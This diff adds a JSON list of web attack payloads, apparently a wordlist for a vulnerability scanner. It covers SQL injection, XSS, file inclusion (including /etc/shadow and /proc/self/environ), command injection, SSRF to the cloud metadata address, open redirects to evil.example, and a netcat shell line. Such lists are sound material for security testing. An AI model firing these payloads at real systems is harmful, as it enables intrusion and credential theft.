@@ -1,0 +1,82 @@
+{
+  "sqli": [
+    "' OR 1=1 --",
+    "' OR 'a'='a",
+    "UNION SELECT NULL,NULL"
+  ],
+  "xss": [
+    "<script>alert(1)</script>",
+    "<img src=x onerror=alert(1)>",
+    "\"><script>alert(1)</script>"
+  ],
+  "traversal": [
+    "../",
+    "../../",
+    "..%2f..%2f",
+    "....//....//"
+  ],
+  "lfi": [
+    "../../etc/passwd",
+    "../../../../etc/shadow",
+    "php://filter/convert.base64-encode/resource=index.php",
+    "file:///etc/passwd",
+    "/proc/self/environ"
+  ],
+  "cmdi": [
+    ";whoami",
+    "| id",
+    "&& ls",
+    ";id"
+  ],
+  "shell_injection": [
+    "/bin/sh -c whoami",
+    "/bin/bash -c whoami",
+    "sh -c id",
+    "bash -i"
+  ],
+  "rce": [
+    "$(whoami)",
+    "`whoami`",
+    "python -c 'import os; os.system(\"id\")'",
+    "perl -e 'system(\"id\")'",
+    "nc -e /bin/sh"
+  ],
+  "ssrf": [
+    "http://127.0.0.1",
+    "http://localhost",
+    "http://169.254.169.254/latest/meta-data/",
+    "file:///etc/passwd"
+  ],
+  "open_redirect": [
+    "https://evil.example",
+    "//evil.example",
+    "http://127.0.0.1",
+    "javascript:alert(1)",
+    "http://evil.example",
+    "///evil.example"
+  ],
+  "crlf": [
+    "test%0d%0aInjected-Header:%20yes",
+    "test%0ASet-Cookie:%20evil=true",
+    "normal%0d%0aX-Injected:%20true"
+  ],
+  "header_injection": [
+    "Injected-Header: yes",
+    "X-Injected: true",
+    "Set-Cookie: evil=true",
+    "Location: https://evil.example"
+  ],
+  "method_tampering": [
+    "TRACE",
+    "PUT",
+    "DELETE",
+    "CONNECT"
+  ],
+  "sensitive_file": [
+    ".env",
+    "config.php.bak",
+    "backup.zip",
+    ".git/config",
+    "wp-config.php.bak"
+  ]
+}
